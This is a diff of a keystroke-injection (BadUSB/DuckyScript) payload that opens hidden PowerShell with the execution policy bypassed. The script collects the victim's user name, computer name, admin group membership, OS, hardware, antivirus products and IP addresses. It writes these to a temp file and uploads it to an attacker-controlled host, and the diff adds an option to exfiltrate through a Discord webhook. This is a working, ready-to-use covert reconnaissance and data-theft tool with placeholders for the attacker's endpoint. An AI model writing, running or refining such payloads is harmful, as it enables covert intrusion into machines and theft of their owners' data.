@@ -2,13 +2,25 @@ DEFAULTDELAY 20
 DELAY 1800
 GUI r
 DELAY 700
-STRING powershell -w hidden -nop -ep bypass -c "$o=$env:TEMP+'\r.txt';'=== #IP# ===';'USER:
-STRING  '+$env:USERNAME+' | '+$env:COMPUTERNAME;whoami /groups | Select-String 'Admin';Get-CimInstance
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$sg=@{s='#SINK#';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};function UD($f){if(!(Test-Path
+STRING  $f)){return};if($sg.s -eq
+STRING  'discord'){$b='----bd'+[guid]::NewGuid().ToString('N');$e=[Text.Encoding]::GetEncoding('iso-88
+STRING 59-1');$n=[IO.Path]::GetFileName($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposi
+STRING tion:
+STRING  form-data; name=`"files[0]`"; filename=`"$n`"`r`nContent-Type:
+STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
+STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
+STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
+STRING h{}}else{try{(New-Object
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\r.txt';'=== #IP#
+STRING  ===';'USER: '+$env:USERNAME+' | '+$env:COMPUTERNAME;whoami /groups | Select-String
+STRING  'Admin';Get-CimInstance
 STRING  Win32_OperatingSystem|%{$_.Caption;$_.Version;$_.InstallDate};Get-CimInstance
 STRING  Win32_ComputerSystem|%{$_.Manufacturer+' '+$_.Model+' RAM
 STRING  '+[math]::Round($_.TotalPhysicalMemory/1GB,1)+'GB'};Get-CimInstance
 STRING  Win32_Processor|%{$_.Name};Get-PSDrive C|%{'DISK FREE
 STRING  '+[math]::Round($_.Free/1GB,1)+'GB'};Get-CimInstance -Namespace root/SecurityCenter2 -Class
-STRING  AntiVirusProduct|%{$_.displayName};ipconfig|Select-String 'IPv4'|Out-File $o -Encoding
-STRING  utf8;$w=New-Object Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$o)|Out-Null"
+STRING  AntiVirusProduct|%{$_.displayName};ipconfig|Select-String 'IPv4'|Out-File $o -Encoding utf8;UD
+STRING  $o"
 ENTER
